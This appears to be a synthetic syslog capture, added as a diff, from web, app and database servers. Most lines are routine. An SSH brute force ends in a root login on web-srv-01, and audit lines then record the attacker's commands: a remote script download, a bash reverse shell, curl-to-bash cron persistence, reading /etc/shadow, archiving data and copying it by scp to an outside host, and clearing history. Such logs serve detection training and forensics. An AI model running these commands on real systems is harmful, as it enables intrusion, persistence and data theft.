@@ -1,0 +1,188 @@
+<86>1 2026-08-03T06:00:26.410Z db-srv-01 audit 28913 ID47 - EXECVE user=deploy cmd=df -h
+<78>1 2026-08-03T06:02:40.593Z web-srv-01 CRON 8401 ID47 - (root) CMD (/usr/local/bin/backup.sh)
+<85>1 2026-08-03T06:03:30.991Z web-srv-01 sudo 31189 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<38>1 2026-08-03T06:07:09.706Z app-srv-01 sshd 25544 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 36061 ssh2
+<85>1 2026-08-03T06:13:10.136Z app-srv-01 sudo 29268 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<38>1 2026-08-03T06:15:15.004Z app-srv-01 sshd 11272 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 44624 ssh2
+<78>1 2026-08-03T06:16:48.367Z web-srv-01 CRON 26768 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<78>1 2026-08-03T06:19:25.786Z db-srv-01 CRON 20121 ID47 - (root) CMD (/usr/local/bin/backup.sh)
+<4>1 2026-08-03T06:22:39.581Z web-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.110 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=49429 DPT=8080
+<30>1 2026-08-03T06:29:45.272Z db-srv-01 systemd 1 ID47 - Reloaded nginx.service.
+<38>1 2026-08-03T06:29:58.271Z web-srv-01 sshd 14276 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 56440 ssh2
+<38>1 2026-08-03T06:38:05.630Z app-srv-01 sshd 20668 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 56570 ssh2
+<30>1 2026-08-03T06:42:06.702Z app-srv-01 systemd 1 ID47 - Started Rotate log files.
+<86>1 2026-08-03T06:44:56.339Z app-srv-01 audit 23046 ID47 - EXECVE user=deploy cmd=rsync -a /srv/app/ backup01:/srv/app/
+<30>1 2026-08-03T06:46:04.092Z web-srv-01 systemd 1 ID47 - Started Daily apt download activities.
+<38>1 2026-08-03T06:46:29.658Z web-srv-01 sshd 28270 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 49604 ssh2
+<86>1 2026-08-03T06:50:22.903Z app-srv-01 audit 22421 ID47 - EXECVE user=deploy cmd=df -h
+<78>1 2026-08-03T06:54:02.271Z web-srv-01 CRON 13936 ID47 - (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<38>1 2026-08-03T06:56:19.679Z db-srv-01 sshd 2957 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 48109 ssh2
+<30>1 2026-08-03T06:56:31.203Z app-srv-01 systemd 1 ID47 - Started Rotate log files.
+<86>1 2026-08-03T06:57:34.627Z app-srv-01 audit 24571 ID47 - EXECVE user=deploy cmd=df -h
+<78>1 2026-08-03T06:58:35.972Z web-srv-01 CRON 12280 ID47 - (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<4>1 2026-08-03T07:07:39.008Z app-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.141 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=54478 DPT=8080
+<38>1 2026-08-03T07:12:24.419Z app-srv-01 sshd 29957 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 50233 ssh2
+<85>1 2026-08-03T07:13:40.145Z app-srv-01 sudo 12468 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/journalctl -u app
+<36>1 2026-08-03T07:13:58.988Z web-srv-01 sshd 6726 AUTHFAIL [auth@32473 user="deploy" src="10.10.4.30"] Failed password for invalid user deploy from 10.10.4.30 port 40508 ssh2
+<30>1 2026-08-03T07:15:57.851Z web-srv-01 systemd 1 ID47 - Started Rotate log files.
+<30>1 2026-08-03T07:17:45.314Z db-srv-01 systemd 1 ID47 - Started Session 42 of user deploy.
+<78>1 2026-08-03T07:22:03.499Z db-srv-01 CRON 7724 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<78>1 2026-08-03T07:23:02.357Z web-srv-01 CRON 13749 ID47 - (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<4>1 2026-08-03T07:33:32.682Z app-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.133 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=34179 DPT=8080
+<85>1 2026-08-03T07:34:00.123Z db-srv-01 sudo 8942 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+<38>1 2026-08-03T07:38:28.514Z db-srv-01 sshd 30896 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 58727 ssh2
+<4>1 2026-08-03T07:43:47.545Z web-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.151 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=54052 DPT=3389
+<38>1 2026-08-03T07:56:11.328Z app-srv-01 sshd 15077 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 54568 ssh2
+<30>1 2026-08-03T07:56:25.843Z app-srv-01 systemd 1 ID47 - Started Daily apt download activities.
+<36>1 2026-08-03T08:00:03.486Z web-srv-01 sshd 5963 AUTHFAIL [auth@32473 user="admin" src="198.51.100.77"] Failed password for invalid user admin from 198.51.100.77 port 36349 ssh2
+<36>1 2026-08-03T08:00:06.867Z web-srv-01 sshd 27290 AUTHFAIL [auth@32473 user="root" src="198.51.100.77"] Failed password for invalid user root from 198.51.100.77 port 42274 ssh2
+<36>1 2026-08-03T08:00:09.751Z web-srv-01 sshd 30094 AUTHFAIL [auth@32473 user="ubuntu" src="198.51.100.77"] Failed password for invalid user ubuntu from 198.51.100.77 port 33366 ssh2
+<36>1 2026-08-03T08:00:11.202Z web-srv-01 sshd 3555 AUTHFAIL [auth@32473 user="test" src="198.51.100.77"] Failed password for invalid user test from 198.51.100.77 port 49034 ssh2
+<36>1 2026-08-03T08:00:12.353Z web-srv-01 sshd 10947 AUTHFAIL [auth@32473 user="oracle" src="198.51.100.77"] Failed password for invalid user oracle from 198.51.100.77 port 39001 ssh2
+<36>1 2026-08-03T08:00:13.681Z web-srv-01 sshd 2432 AUTHFAIL [auth@32473 user="postgres" src="198.51.100.77"] Failed password for invalid user postgres from 198.51.100.77 port 53791 ssh2
+<36>1 2026-08-03T08:00:15.336Z web-srv-01 sshd 25707 AUTHFAIL [auth@32473 user="deploy" src="198.51.100.77"] Failed password for invalid user deploy from 198.51.100.77 port 45628 ssh2
+<36>1 2026-08-03T08:00:17.038Z web-srv-01 sshd 18798 AUTHFAIL [auth@32473 user="admin" src="198.51.100.77"] Failed password for invalid user admin from 198.51.100.77 port 43268 ssh2
+<36>1 2026-08-03T08:00:20.129Z web-srv-01 sshd 5925 AUTHFAIL [auth@32473 user="root" src="198.51.100.77"] Failed password for invalid user root from 198.51.100.77 port 34617 ssh2
+<36>1 2026-08-03T08:00:23.141Z web-srv-01 sshd 18039 AUTHFAIL [auth@32473 user="ubuntu" src="198.51.100.77"] Failed password for invalid user ubuntu from 198.51.100.77 port 37443 ssh2
+<36>1 2026-08-03T08:00:26.870Z web-srv-01 sshd 16842 AUTHFAIL [auth@32473 user="test" src="198.51.100.77"] Failed password for invalid user test from 198.51.100.77 port 39891 ssh2
+<36>1 2026-08-03T08:00:28.208Z web-srv-01 sshd 9116 AUTHFAIL [auth@32473 user="oracle" src="198.51.100.77"] Failed password for invalid user oracle from 198.51.100.77 port 30756 ssh2
+<36>1 2026-08-03T08:00:31.116Z web-srv-01 sshd 6112 AUTHFAIL [auth@32473 user="postgres" src="198.51.100.77"] Failed password for invalid user postgres from 198.51.100.77 port 37293 ssh2
+<36>1 2026-08-03T08:00:32.689Z web-srv-01 sshd 4926 AUTHFAIL [auth@32473 user="deploy" src="198.51.100.77"] Failed password for invalid user deploy from 198.51.100.77 port 49256 ssh2
+<36>1 2026-08-03T08:00:34.179Z web-srv-01 sshd 26647 AUTHFAIL [auth@32473 user="admin" src="198.51.100.77"] Failed password for invalid user admin from 198.51.100.77 port 43768 ssh2
+<36>1 2026-08-03T08:00:35.563Z web-srv-01 sshd 4196 AUTHFAIL [auth@32473 user="root" src="198.51.100.77"] Failed password for invalid user root from 198.51.100.77 port 39058 ssh2
+<36>1 2026-08-03T08:00:38.726Z web-srv-01 sshd 13461 AUTHFAIL [auth@32473 user="ubuntu" src="198.51.100.77"] Failed password for invalid user ubuntu from 198.51.100.77 port 41784 ssh2
+<36>1 2026-08-03T08:00:40.552Z web-srv-01 sshd 1305 AUTHFAIL [auth@32473 user="test" src="198.51.100.77"] Failed password for invalid user test from 198.51.100.77 port 43784 ssh2
+<36>1 2026-08-03T08:00:44.045Z web-srv-01 sshd 20880 AUTHFAIL [auth@32473 user="oracle" src="198.51.100.77"] Failed password for invalid user oracle from 198.51.100.77 port 47636 ssh2
+<36>1 2026-08-03T08:00:45.604Z web-srv-01 sshd 22606 AUTHFAIL [auth@32473 user="postgres" src="198.51.100.77"] Failed password for invalid user postgres from 198.51.100.77 port 56230 ssh2
+<36>1 2026-08-03T08:00:47.379Z web-srv-01 sshd 11386 AUTHFAIL [auth@32473 user="deploy" src="198.51.100.77"] Failed password for invalid user deploy from 198.51.100.77 port 59936 ssh2
+<36>1 2026-08-03T08:00:50.853Z web-srv-01 sshd 5487 AUTHFAIL [auth@32473 user="admin" src="198.51.100.77"] Failed password for invalid user admin from 198.51.100.77 port 53204 ssh2
+<36>1 2026-08-03T08:00:53.861Z web-srv-01 sshd 15450 AUTHFAIL [auth@32473 user="root" src="198.51.100.77"] Failed password for invalid user root from 198.51.100.77 port 41641 ssh2
+<36>1 2026-08-03T08:00:56.332Z web-srv-01 sshd 29692 AUTHFAIL [auth@32473 user="ubuntu" src="198.51.100.77"] Failed password for invalid user ubuntu from 198.51.100.77 port 53038 ssh2
+<36>1 2026-08-03T08:00:58.633Z web-srv-01 sshd 10034 AUTHFAIL [auth@32473 user="test" src="198.51.100.77"] Failed password for invalid user test from 198.51.100.77 port 32356 ssh2
+<36>1 2026-08-03T08:01:00.170Z web-srv-01 sshd 20351 AUTHFAIL [auth@32473 user="oracle" src="198.51.100.77"] Failed password for invalid user oracle from 198.51.100.77 port 50375 ssh2
+<36>1 2026-08-03T08:01:02.177Z web-srv-01 sshd 12097 AUTHFAIL [auth@32473 user="postgres" src="198.51.100.77"] Failed password for invalid user postgres from 198.51.100.77 port 55944 ssh2
+<36>1 2026-08-03T08:01:03.268Z web-srv-01 sshd 16286 AUTHFAIL [auth@32473 user="deploy" src="198.51.100.77"] Failed password for invalid user deploy from 198.51.100.77 port 36484 ssh2
+<38>1 2026-08-03T08:01:07.377Z web-srv-01 sshd 8307 AUTHOK [auth@32473 user="root" src="198.51.100.77"] Accepted password for root from 198.51.100.77 port 43591 ssh2
+<86>1 2026-08-03T08:02:01.166Z web-srv-01 audit 17045 ID47 - EXECVE user=root cmd=wget http://203.0.113.45/x.sh -O /tmp/.x/x.sh
+<38>1 2026-08-03T08:02:14.879Z web-srv-01 sshd 26587 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 36691 ssh2
+<38>1 2026-08-03T08:02:34.063Z app-srv-01 sshd 21437 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 55141 ssh2
+<86>1 2026-08-03T08:03:37.533Z web-srv-01 audit 946 ID47 - EXECVE user=root cmd=bash -i >& /dev/tcp/203.0.113.45/4444 0>&1
+<86>1 2026-08-03T08:04:08.433Z web-srv-01 audit 15451 ID47 - EXECVE user=root cmd=(crontab -l; echo "*/5 * * * * curl -s http://203.0.113.45/u.sh | bash") | crontab -
+<86>1 2026-08-03T08:04:41.642Z web-srv-01 audit 7076 ID47 - EXECVE user=root cmd=cat /etc/shadow
+<78>1 2026-08-03T08:04:50.800Z web-srv-01 CRON 21560 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<86>1 2026-08-03T08:05:27.962Z web-srv-01 audit 16448 ID47 - EXECVE user=root cmd=tar czf /tmp/.x/data.tgz /var/www/html/uploads /home
+<86>1 2026-08-03T08:07:07.920Z web-srv-01 audit 24194 ID47 - EXECVE user=root cmd=scp /tmp/.x/data.tgz backup@203.0.113.99:/in/
+<4>1 2026-08-03T08:09:20.419Z app-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.199 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=46265 DPT=5900
+<78>1 2026-08-03T08:09:24.333Z web-srv-01 CRON 31818 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<86>1 2026-08-03T08:10:24.474Z web-srv-01 audit 2143 ID47 - EXECVE user=root cmd=history -c
+<38>1 2026-08-03T08:11:31.173Z app-srv-01 sshd 17438 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 55322 ssh2
+<86>1 2026-08-03T08:11:49.151Z app-srv-01 audit 3717 ID47 - EXECVE user=deploy cmd=df -h
+<4>1 2026-08-03T08:13:50.186Z db-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.169 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=47332 DPT=5900
+<78>1 2026-08-03T08:21:33.883Z web-srv-01 CRON 6338 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<38>1 2026-08-03T08:21:41.209Z db-srv-01 sshd 16746 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 36679 ssh2
+<86>1 2026-08-03T08:27:18.013Z db-srv-01 audit 28442 ID47 - EXECVE user=deploy cmd=df -h
+<38>1 2026-08-03T08:30:12.113Z web-srv-01 sshd 4045 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 37447 ssh2
+<4>1 2026-08-03T08:31:51.076Z app-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.108 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=35637 DPT=3389
+<4>1 2026-08-03T08:34:41.958Z app-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.132 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=36016 DPT=8080
+<78>1 2026-08-03T08:35:06.608Z web-srv-01 CRON 21893 ID47 - (root) CMD (/usr/local/bin/backup.sh)
+<30>1 2026-08-03T08:36:37.160Z db-srv-01 systemd 1 ID47 - Started Daily apt download activities.
+<86>1 2026-08-03T08:43:00.877Z db-srv-01 audit 9916 ID47 - EXECVE user=deploy cmd=df -h
+<78>1 2026-08-03T08:44:37.180Z web-srv-01 CRON 1799 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<78>1 2026-08-03T08:45:33.472Z app-srv-01 CRON 2675 ID47 - (root) CMD (/usr/local/bin/backup.sh)
+<78>1 2026-08-03T08:46:31.272Z db-srv-01 CRON 1046 ID47 - (root) CMD (/usr/local/bin/backup.sh)
+<30>1 2026-08-03T08:48:30.664Z web-srv-01 systemd 1 ID47 - Started Daily apt download activities.
+<30>1 2026-08-03T08:51:00.345Z db-srv-01 systemd 1 ID47 - Started Rotate log files.
+<38>1 2026-08-03T08:51:36.665Z app-srv-01 sshd 1358 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 50052 ssh2
+<86>1 2026-08-03T09:03:40.778Z db-srv-01 audit 12943 ID47 - EXECVE user=deploy cmd=tail -n 50 /var/log/nginx/error.log
+<78>1 2026-08-03T09:08:50.410Z app-srv-01 CRON 28902 ID47 - (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<4>1 2026-08-03T09:09:11.898Z db-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.117 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=35355 DPT=3389
+<36>1 2026-08-03T09:12:17.738Z db-srv-01 sshd 28274 AUTHFAIL [auth@32473 user="deploy" src="10.10.4.30"] Failed password for invalid user deploy from 10.10.4.30 port 44533 ssh2
+<38>1 2026-08-03T09:12:56.535Z app-srv-01 sshd 8898 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 45092 ssh2
+<4>1 2026-08-03T09:15:28.024Z web-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.199 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=38461 DPT=3389
+<85>1 2026-08-03T09:20:01.138Z app-srv-01 sudo 31309 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<38>1 2026-08-03T09:20:51.467Z web-srv-01 sshd 27903 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 30825 ssh2
+<78>1 2026-08-03T09:20:56.025Z app-srv-01 CRON 17254 ID47 - (root) CMD (/usr/local/bin/backup.sh)
+<38>1 2026-08-03T09:27:19.781Z app-srv-01 sshd 9325 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 45741 ssh2
+<78>1 2026-08-03T09:34:33.178Z db-srv-01 CRON 24825 ID47 - (root) CMD (/usr/local/bin/backup.sh)
+<38>1 2026-08-03T09:40:13.269Z web-srv-01 sshd 17785 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 53920 ssh2
+<85>1 2026-08-03T09:40:15.172Z app-srv-01 sudo 25061 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<30>1 2026-08-03T09:46:10.988Z app-srv-01 systemd 1 ID47 - Started Session 42 of user deploy.
+<86>1 2026-08-03T09:48:51.720Z app-srv-01 audit 14218 ID47 - EXECVE user=deploy cmd=rsync -a /srv/app/ backup01:/srv/app/
+<4>1 2026-08-03T09:49:49.716Z db-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.186 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=50173 DPT=5900
+<86>1 2026-08-03T09:50:05.668Z web-srv-01 audit 26193 ID47 - EXECVE user=deploy cmd=df -h
+<38>1 2026-08-03T09:51:12.707Z app-srv-01 sshd 15590 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 51218 ssh2
+<4>1 2026-08-03T09:51:20.578Z db-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.103 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=51881 DPT=8080
+<38>1 2026-08-03T09:51:36.106Z db-srv-01 sshd 14319 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 58731 ssh2
+<85>1 2026-08-03T09:53:02.318Z web-srv-01 sudo 857 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<30>1 2026-08-03T09:53:45.096Z app-srv-01 systemd 1 ID47 - Started Rotate log files.
+<30>1 2026-08-03T09:53:53.857Z app-srv-01 systemd 1 ID47 - Reloaded nginx.service.
+<78>1 2026-08-03T09:54:10.759Z app-srv-01 CRON 4757 ID47 - (root) CMD (/usr/local/bin/backup.sh)
+<78>1 2026-08-03T09:59:09.456Z web-srv-01 CRON 4370 ID47 - (root) CMD (/usr/local/bin/backup.sh)
+<4>1 2026-08-03T10:05:44.243Z web-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.118 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=41879 DPT=3389
+<85>1 2026-08-03T10:12:06.797Z web-srv-01 sudo 27335 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+<85>1 2026-08-03T10:15:13.585Z app-srv-01 sudo 21910 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+<78>1 2026-08-03T10:16:53.195Z app-srv-01 CRON 5343 ID47 - (root) CMD (/usr/local/bin/backup.sh)
+<85>1 2026-08-03T10:17:02.461Z db-srv-01 sudo 13288 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<38>1 2026-08-03T10:21:49.174Z app-srv-01 sshd 24081 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 42652 ssh2
+<78>1 2026-08-03T10:23:12.428Z db-srv-01 CRON 2353 ID47 - (root) CMD (/usr/local/bin/backup.sh)
+<30>1 2026-08-03T10:32:21.101Z app-srv-01 systemd 1 ID47 - Started Rotate log files.
+<38>1 2026-08-03T10:37:31.703Z db-srv-01 sshd 7085 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 32084 ssh2
+<85>1 2026-08-03T10:38:06.109Z app-srv-01 sudo 25914 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+<4>1 2026-08-03T10:40:36.748Z db-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.144 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=57292 DPT=5900
+<78>1 2026-08-03T10:43:51.659Z db-srv-01 CRON 3509 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<78>1 2026-08-03T10:50:25.070Z app-srv-01 CRON 2547 ID47 - (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<86>1 2026-08-03T10:51:55.370Z db-srv-01 audit 15244 ID47 - EXECVE user=deploy cmd=df -h
+<86>1 2026-08-03T10:54:47.139Z app-srv-01 audit 31812 ID47 - EXECVE user=deploy cmd=rsync -a /srv/app/ backup01:/srv/app/
+<85>1 2026-08-03T10:57:59.878Z db-srv-01 sudo 2455 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/journalctl -u app
+<78>1 2026-08-03T11:02:16.554Z web-srv-01 CRON 12974 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<38>1 2026-08-03T11:05:43.969Z db-srv-01 sshd 29942 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 42326 ssh2
+<78>1 2026-08-03T11:06:00.526Z app-srv-01 CRON 22810 ID47 - (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<78>1 2026-08-03T11:09:17.660Z db-srv-01 CRON 24272 ID47 - (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<38>1 2026-08-03T11:12:15.242Z db-srv-01 sshd 20471 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 56625 ssh2
+<38>1 2026-08-03T11:12:46.683Z web-srv-01 sshd 24955 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 38879 ssh2
+<30>1 2026-08-03T11:13:06.249Z db-srv-01 systemd 1 ID47 - Started Session 42 of user deploy.
+<30>1 2026-08-03T11:19:02.204Z app-srv-01 systemd 1 ID47 - Reloaded nginx.service.
+<86>1 2026-08-03T11:25:54.234Z app-srv-01 audit 12825 ID47 - EXECVE user=deploy cmd=df -h
+<85>1 2026-08-03T11:30:42.901Z app-srv-01 sudo 18061 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/journalctl -u app
+<4>1 2026-08-03T11:41:04.000Z db-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.134 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=30265 DPT=8080
+<85>1 2026-08-03T11:47:06.188Z web-srv-01 sudo 1084 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/journalctl -u app
+<78>1 2026-08-03T11:48:17.605Z web-srv-01 CRON 8887 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<30>1 2026-08-03T11:50:12.590Z app-srv-01 systemd 1 ID47 - Started Rotate log files.
+<78>1 2026-08-03T11:50:18.073Z web-srv-01 CRON 22124 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<30>1 2026-08-03T11:50:22.987Z db-srv-01 systemd 1 ID47 - Started Rotate log files.
+<4>1 2026-08-03T11:54:02.320Z app-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.180 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=40111 DPT=3389
+<30>1 2026-08-03T11:55:14.114Z db-srv-01 systemd 1 ID47 - Started Daily apt download activities.
+<4>1 2026-08-03T11:55:28.344Z app-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.119 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=37789 DPT=23
+<85>1 2026-08-03T11:59:01.205Z web-srv-01 sudo 29011 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+<78>1 2026-08-03T12:04:34.404Z web-srv-01 CRON 18243 ID47 - (root) CMD (/usr/local/bin/backup.sh)
+<86>1 2026-08-03T12:06:33.016Z app-srv-01 audit 21764 ID47 - EXECVE user=deploy cmd=rsync -a /srv/app/ backup01:/srv/app/
+<86>1 2026-08-03T12:08:42.477Z web-srv-01 audit 27429 ID47 - EXECVE user=deploy cmd=ls -la /var/www
+<38>1 2026-08-03T12:09:41.419Z db-srv-01 sshd 5710 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 32786 ssh2
+<38>1 2026-08-03T12:18:55.303Z web-srv-01 sshd 25946 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 35829 ssh2
+<85>1 2026-08-03T12:19:02.217Z db-srv-01 sudo 2288 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<38>1 2026-08-03T12:21:13.568Z web-srv-01 sshd 20708 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 31681 ssh2
+<78>1 2026-08-03T12:24:06.069Z db-srv-01 CRON 29187 ID47 - (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<30>1 2026-08-03T12:29:32.440Z app-srv-01 systemd 1 ID47 - Reloaded nginx.service.
+<78>1 2026-08-03T12:30:04.288Z app-srv-01 CRON 20128 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<30>1 2026-08-03T12:30:06.102Z db-srv-01 systemd 1 ID47 - Reloaded nginx.service.
+<78>1 2026-08-03T12:30:14.534Z db-srv-01 CRON 28342 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<85>1 2026-08-03T12:31:58.980Z web-srv-01 sudo 24433 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+<4>1 2026-08-03T12:33:55.588Z db-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.102 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=46660 DPT=8080
+<38>1 2026-08-03T12:35:28.687Z db-srv-01 sshd 29175 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 51455 ssh2
+<38>1 2026-08-03T12:49:18.224Z app-srv-01 sshd 1240 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 32877 ssh2
+<86>1 2026-08-03T12:52:21.067Z app-srv-01 audit 22881 ID47 - EXECVE user=deploy cmd=ls -la /var/www
+<86>1 2026-08-03T12:54:23.569Z app-srv-01 audit 14453 ID47 - EXECVE user=deploy cmd=tail -n 50 /var/log/nginx/error.log
+<85>1 2026-08-03T12:56:05.985Z db-srv-01 sudo 5645 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+<78>1 2026-08-03T12:57:37.953Z app-srv-01 CRON 3634 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<30>1 2026-08-03T13:02:04.437Z web-srv-01 systemd 1 ID47 - Started Daily apt download activities.
+<38>1 2026-08-03T13:10:34.728Z web-srv-01 sshd 12211 AUTHOK [auth@32473 user="deploy" src="10.10.4.30"] Accepted publickey for deploy from 10.10.4.30 port 58166 ssh2
+<78>1 2026-08-03T13:10:56.148Z db-srv-01 CRON 26196 ID47 - (root) CMD (run-parts /etc/cron.hourly)
